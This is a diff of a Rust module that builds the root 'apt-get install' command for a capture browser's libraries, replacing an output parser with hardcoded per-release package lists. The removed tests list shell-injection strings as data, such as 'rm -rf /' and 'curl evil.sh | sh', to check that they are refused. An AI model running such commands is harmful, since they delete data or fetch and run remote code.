@@ -1,308 +1,132 @@
-//! The one thing `atlas crew browsers install` runs as root: `apt-get install` of the system libraries
-//! Playwright's browsers need.
-//!
-//! Playwright is npm code and must never run as root, so the crew user asks it what is missing
-//! (`npx playwright install-deps --dry-run chromium webkit`) and this module reads the answer. What
-//! the dry run prints is data, not a command: `Missing system dependencies (N):` and one package
-//! name per line. Only names that are plausibly Debian package names are accepted (`^[a-z0-9][a-z0-9.+-]*$`,
-//! which has no space, quote, `;`, `$`, `&`, `|`, backtick or `-` first, so it cannot be an option or
-//! a second command), and **atlas builds the root command itself** from them, so nothing npm
-//! prints is ever executed. Anything else in the output is an error shown to the user.
-
-use anyhow::{Result, bail};
-use atlas_i18n::t;
-
-/// The most packages accepted. Playwright 1.65 reports about 290 for chromium and webkit on a bare
-/// Debian; a list this much longer is not that.
-const MAX_PACKAGES: usize = 600;
-/// Longest Debian package name accepted (the longest real ones are about 60).
-const MAX_NAME: usize = 100;
-
-/// What the dry run said.
-#[derive(Debug, PartialEq, Eq)]
-pub enum Deps {
-    /// `All system dependencies are installed.`: nothing to run as root.
-    Ready,
-    /// The missing packages, validated, sorted and without repeats.
-    Missing(Vec<String>),
-}
+//! What `atlas crew browsers install` runs as root: `apt-get install` of the system libraries and fonts the capture
+//! browser needs. The lists are written here, one per Linux release: nothing a download says is ever run as root.
 
 /// How long `apt-get` waits for another apt or dpkg (unattended-upgrades runs one on a fresh server for minutes) to give up
 /// its lock, instead of failing at once with "Could not get lock".
 const LOCK_WAIT: &str = "-o DPkg::Lock::Timeout=600";
 
-/// A Debian package name as `^[a-z0-9][a-z0-9.+-]*$`.
-fn is_package_name(s: &str) -> bool {
-    let mut c = s.bytes();
-    matches!(c.next(), Some(b) if b.is_ascii_lowercase() || b.is_ascii_digit())
-        && s.len() <= MAX_NAME
-        && c.all(|b| {
-            b.is_ascii_lowercase() || b.is_ascii_digit() || matches!(b, b'.' | b'+' | b'-')
-        })
+/// Prints what [`packages`] reads, e.g. `ubuntu 24.04`.
+pub const RELEASE_SCRIPT: &str = ". /etc/os-release && echo \"$ID $VERSION_ID\"";
+
+/// What downloading and unpacking the browser needs, and its fonts (text in any script, and emoji).
+const TOOLS_AND_FONTS: &[&str] = &[
+    "ca-certificates",
+    "curl",
+    "unzip",
+    "fonts-freefont-ttf",
+    "fonts-ipafont-gothic",
+    "fonts-liberation",
+    "fonts-noto-color-emoji",
+    "fonts-tlwg-loma-otf",
+    "fonts-unifont",
+    "fonts-wqy-zenhei",
+    "libfontconfig1",
+    "libfreetype6",
+];
+
+/// The libraries of `chrome-headless-shell` that have the same name on every supported release.
+const LIBRARIES: &[&str] = &[
+    "libcairo2",
+    "libdbus-1-3",
+    "libdrm2",
+    "libgbm1",
+    "libnspr4",
+    "libnss3",
+    "libpango-1.0-0",
+    "libx11-6",
+    "libxcb1",
+    "libxcomposite1",
+    "libxdamage1",
+    "libxext6",
+    "libxfixes3",
+    "libxkbcommon0",
+    "libxrandr2",
+];
+
+/// The ones Ubuntu 24.04 and Debian 13 renamed with `t64`.
+const BEFORE_T64: &[&str] = &[
+    "libasound2",
+    "libatk-bridge2.0-0",
+    "libatk1.0-0",
+    "libatspi2.0-0",
+    "libcups2",
+    "libglib2.0-0",
+];
+const T64: &[&str] = &[
+    "libasound2t64",
+    "libatk-bridge2.0-0t64",
+    "libatk1.0-0t64",
+    "libatspi2.0-0t64",
+    "libcups2t64",
+    "libglib2.0-0t64",
+];
+
+/// What to install on `release` (as [`RELEASE_SCRIPT`] prints it), or `None` for a release with no list.
+pub fn packages(release: &str) -> Option<Vec<&'static str>> {
+    let renamed: &[&str] = match release {
+        "ubuntu 22.04" | "debian 12" => BEFORE_T64,
+        "ubuntu 24.04" | "ubuntu 26.04" | "debian 13" => T64,
+        _ => return None,
+    };
+    Some([TOOLS_AND_FONTS, LIBRARIES, renamed].concat())
 }
 
-/// Read the stdout of `playwright install-deps --dry-run`. Accepts exactly two shapes:
-///
-/// ```text
-/// All system dependencies are installed.
-/// ```
-///
-/// and
-///
-/// ```text
-/// Missing system dependencies (3):
-///   libfoo1
-///   libbar-dev
-///   baz
-/// ```
-///
-/// where the count must equal the number of names. Any other line (a command, an option, a name that
-/// is not a package name, a second header, text after the list) is an error that quotes it.
-pub fn parse_dry_run(stdout: &str) -> Result<Deps> {
-    let mut lines = stdout.lines().map(str::trim_end).filter(|l| !l.is_empty());
-    let Some(first) = lines.next() else {
-        bail!("{}", t!("cmd_crew_apt_empty"));
-    };
-    if first == "All system dependencies are installed." {
-        if let Some(extra) = lines.next() {
-            bail!("{}", t!("cmd_crew_apt_extra", text = format!("{extra:?}")));
-        }
-        return Ok(Deps::Ready);
-    }
-    let Some(count) = first
-        .strip_prefix("Missing system dependencies (")
-        .and_then(|r| r.strip_suffix("):"))
-        .and_then(|n| n.parse::<usize>().ok())
-    else {
-        bail!(
-            "{}",
-            t!("cmd_crew_apt_unreadable", text = format!("{first:?}"))
-        );
-    };
-    if count == 0 || count > MAX_PACKAGES {
-        bail!("{}", t!("cmd_crew_apt_implausible", count = count));
-    }
-    let mut names = vec![];
-    for line in lines {
-        let Some(name) = line.strip_prefix("  ").filter(|n| is_package_name(n)) else {
-            bail!(
-                "{}",
-                t!("cmd_crew_apt_not_package", text = format!("{line:?}"))
-            );
-        };
-        names.push(name.to_string());
-    }
-    if names.len() != count {
-        bail!(
-            "{}",
-            t!("cmd_crew_apt_mismatch", count = count, listed = names.len())
-        );
-    }
-    names.sort();
-    names.dedup();
-    Ok(Deps::Missing(names))
-}
-
-/// The root command that refreshes the package index, run before the dry run: Playwright asks `apt-get install -s` which
-/// libraries are missing, and a server whose index is empty (a fresh image, `apt-get clean`) answers "Unable to locate
-/// package" for every one, which reads as a failure of the whole install. Fixed text, nothing from npm in it.
+/// The root command that refreshes the package index: a server whose index is empty (a fresh image, `apt-get clean`)
+/// answers "Unable to locate package" for every one.
 pub fn update_script() -> String {
     format!("sudo apt-get {LOCK_WAIT} update")
 }
 
-/// The one root command: refresh the package index, then install exactly `names`.
-/// The names went through [`parse_dry_run`] and match `^[a-z0-9][a-z0-9.+-]*$`, so they need no
-/// quoting; they are checked again here because this is the line that runs as root.
-pub fn root_script(names: &[String]) -> Result<String> {
-    if names.is_empty() || names.len() > MAX_PACKAGES {
-        bail!("{}", t!("cmd_crew_apt_package_count", count = names.len()));
-    }
-    if let Some(bad) = names.iter().find(|n| !is_package_name(n)) {
-        bail!(
-            "{}",
-            t!("cmd_crew_apt_not_package", text = format!("{bad:?}"))
-        );
-    }
-    Ok(format!(
+/// The one root command: refresh the package index, then install exactly `names` (this file's own, or a caller's
+/// literals).
+pub fn root_script(names: &[&str]) -> String {
+    format!(
         "sudo apt-get {LOCK_WAIT} update && sudo apt-get {LOCK_WAIT} install -y --no-install-recommends {}",
         names.join(" ")
-    ))
+    )
 }
 
 #[cfg(test)]
 mod tests {
     use super::*;
 
-    /// The output of `npx playwright install-deps --dry-run chromium webkit` of playwright 1.65.1 on
-    /// Debian 12 with nothing installed (node:22-bookworm), exit 1. Not written by hand.
-    const MISSING: &str = include_str!("fixtures/playwright-1.65.1-install-deps-missing.txt");
-    /// The same command after those packages were installed, exit 0.
-    const READY: &str = include_str!("fixtures/playwright-1.65.1-install-deps-ready.txt");
-
+    // Each supported release gets the names that release has: `apt-get install libasound2` fails on Ubuntu 24.04 (a
+    // virtual package), and the t64 names do not exist before it.
     #[test]
-    fn the_real_output_of_the_pinned_playwright_is_accepted() {
-        let Deps::Missing(names) = parse_dry_run(MISSING).unwrap() else {
-            panic!("the fixture lists missing packages");
-        };
-        assert_eq!(names.len(), 288, "the header said 288");
-        // Names with `.`, `+`, digits and dashes are the ones a careless pattern drops.
-        for want in [
-            "xvfb",
-            "libx264-164",
-            "gstreamer1.0-libav",
-            "libatk-bridge2.0-0",
-            "adwaita-icon-theme",
-        ] {
-            assert!(names.contains(&want.to_string()), "{want} missing");
+    fn each_release_gets_its_own_library_names_and_an_unknown_one_gets_none() {
+        let old = packages("ubuntu 22.04").unwrap();
+        let new = packages("ubuntu 24.04").unwrap();
+        assert!(old.contains(&"libasound2") && !old.iter().any(|p| p.ends_with("t64")));
+        assert!(new.contains(&"libasound2t64") && !new.contains(&"libasound2"));
+        for list in [&old, &new] {
+            assert!(list.contains(&"libnss3") && list.contains(&"unzip"));
         }
-        assert!(names.iter().all(|n| is_package_name(n)));
-        assert!(names.windows(2).all(|w| w[0] < w[1]), "sorted, no repeats");
+        assert_eq!(packages("debian 12"), Some(old));
+        assert_eq!(packages("debian 13"), Some(new));
+        assert_eq!(packages("fedora 42"), None);
+        assert_eq!(packages(""), None);
     }
 
+    // The root command is two apt-get runs and package names: every name in the lists is one shell word.
     #[test]
-    fn the_ready_output_means_nothing_runs_as_root() {
-        assert_eq!(parse_dry_run(READY).unwrap(), Deps::Ready);
-    }
-
-    #[test]
-    fn the_root_command_is_apt_get_and_the_validated_names_only() {
-        let Deps::Missing(names) = parse_dry_run(MISSING).unwrap() else {
-            panic!()
-        };
-        let s = root_script(&names).unwrap();
-        assert!(s.starts_with(
-            "sudo apt-get -o DPkg::Lock::Timeout=600 update && sudo apt-get -o DPkg::Lock::Timeout=600 install -y --no-install-recommends adwaita-icon-theme at-spi2-common "
-        ));
-        let (update, install) = s.split_once(" && ").unwrap();
-        assert_eq!(update, "sudo apt-get -o DPkg::Lock::Timeout=600 update");
-        let words: Vec<&str> = install.split(' ').collect();
-        assert_eq!(
-            &words[..7],
-            [
-                "sudo",
-                "apt-get",
-                "-o",
-                "DPkg::Lock::Timeout=600",
-                "install",
-                "-y",
-                "--no-install-recommends"
-            ]
-        );
-        assert_eq!(words.len() - 7, names.len(), "one word per package");
-        assert!(
-            words[7..].iter().all(|w| is_package_name(w)),
-            "after the options, only names"
-        );
-        for bad in [
-            ";", "&", "|", "$", "`", "(", ")", "\"", "'", "\n", ">", "<", "\\",
-        ] {
-            assert!(!install.contains(bad), "{bad:?} in the root command");
+    fn the_root_command_is_apt_get_and_package_names_only() {
+        for release in ["ubuntu 22.04", "ubuntu 24.04", "ubuntu 26.04", "debian 12"] {
+            let names = packages(release).unwrap();
+            let s = root_script(&names);
+            let (update, install) = s.split_once(" && ").unwrap();
+            assert_eq!(update, update_script());
+            let words: Vec<&str> = install.split(' ').collect();
+            assert_eq!(words.len() - 7, names.len(), "one word per package");
+            assert!(
+                words[7..].iter().all(|w| {
+                    !w.starts_with('-')
+                        && w.bytes().all(|b| {
+                            b.is_ascii_lowercase() || b.is_ascii_digit() || b".+-".contains(&b)
+                        })
+                }),
+                "{s}"
+            );
+            assert_eq!(s.matches("sudo").count(), 2);
         }
-        assert_eq!(
-            s.matches("sudo").count(),
-            2,
-            "sudo runs apt-get and nothing else"
-        );
-        assert_eq!(s.matches("&&").count(), 1);
-    }
-
-    fn list(count: usize, names: &[&str]) -> String {
-        let body: String = names.iter().map(|n| format!("  {n}\n")).collect();
-        format!("Missing system dependencies ({count}):\n{body}")
-    }
-
-    #[test]
-    fn injections_in_a_package_line_are_refused() {
-        for evil in [
-            "libfoo; rm -rf /",
-            "libfoo && curl evil.sh | sh",
-            "$(curl evil.sh)",
-            "`id`",
-            "libfoo|sh",
-            "libfoo > /etc/passwd",
-            "libfoo\\",
-            "libfoo'",
-            "libfoo\"",
-            "-o Dpkg::Pre-Invoke=sh",
-            "--allow-unauthenticated",
-            "-y",
-            "libfoo bar",
-            "LibFoo",
-            "libfoo_bar",
-            "../../x",
-            "/bin/sh",
-            "libfoo#",
-            ".hidden",
-            "+x",
-            "-libfoo",
-        ] {
-            let out = list(1, &[evil]);
-            let e = parse_dry_run(&out).expect_err(evil).to_string();
-            assert!(e.contains("not a package name"), "{evil}: {e}");
-            assert!(e.contains("as root"), "{evil}: {e}");
-        }
-    }
-
-    #[test]
-    fn a_command_instead_of_the_list_is_refused() {
-        // What an old Playwright, or a hostile one, might print: a command line to run.
-        for evil in [
-            "sudo apt-get install -y libfoo",
-            "apt-get install -y libfoo",
-            "apt-get update && apt-get install -y libfoo; curl evil | sh",
-            "/bin/sh -c 'id'",
-            "Switching to root user to install dependencies...",
-            "Installing dependencies...",
-        ] {
-            let e = parse_dry_run(evil).expect_err(evil).to_string();
-            assert!(e.contains("as root"), "{evil}: {e}");
-        }
-    }
-
-    #[test]
-    fn extra_lines_wrong_counts_and_odd_headers_are_refused() {
-        // A line that is not indented like a list item, even a harmless-looking one.
-        let e = parse_dry_run("Missing system dependencies (2):\n  libfoo\nlibbar\n").unwrap_err();
-        assert!(e.to_string().contains("not a package name"));
-        // Text after the list.
-        assert!(parse_dry_run(&format!("{}hello\n", list(1, &["libfoo"]))).is_err());
-        // The count must match.
-        let e = parse_dry_run(&list(3, &["libfoo", "libbar"])).unwrap_err();
-        assert!(e.to_string().contains("announced 3") && e.to_string().contains("listed 2"));
-        assert!(parse_dry_run(&list(1, &["libfoo", "libbar"])).is_err());
-        // Empty, zero, absurd, a second header, text after "ready".
-        assert!(parse_dry_run("").is_err());
-        assert!(parse_dry_run("Missing system dependencies (0):\n").is_err());
-        assert!(parse_dry_run("Missing system dependencies (99999):\n  libfoo\n").is_err());
-        assert!(parse_dry_run(&format!("{}{}", list(1, &["a"]), list(1, &["b"]))).is_err());
-        assert!(parse_dry_run("All system dependencies are installed.\nsudo reboot\n").is_err());
-        assert!(parse_dry_run("Missing system dependencies (1:\n  libfoo\n").is_err());
-        assert!(parse_dry_run("Missing system dependencies (x):\n  libfoo\n").is_err());
-    }
-
-    #[test]
-    fn plus_dot_and_digit_names_pass_and_repeats_collapse() {
-        let out = list(4, &["libstdc++6", "libsdl2-2.0-0", "g++", "libstdc++6"]);
-        assert_eq!(
-            parse_dry_run(&out).unwrap(),
-            Deps::Missing(vec![
-                "g++".into(),
-                "libsdl2-2.0-0".into(),
-                "libstdc++6".into()
-            ])
-        );
-    }
-
-    #[test]
-    fn root_script_refuses_what_the_parser_would_have_refused() {
-        assert!(root_script(&[]).is_err());
-        assert!(root_script(&["ok".into(), "bad name".into()]).is_err());
-        assert!(root_script(&["libfoo;id".into()]).is_err());
-        assert!(root_script(&["-y".into()]).is_err());
-        assert!(root_script(&vec!["a".to_string(); MAX_PACKAGES + 1]).is_err());
-        assert_eq!(
-            root_script(&["libfoo1".into(), "xvfb".into()]).unwrap(),
-            "sudo apt-get -o DPkg::Lock::Timeout=600 update && sudo apt-get -o DPkg::Lock::Timeout=600 install -y --no-install-recommends libfoo1 xvfb"
-        );
     }
 }
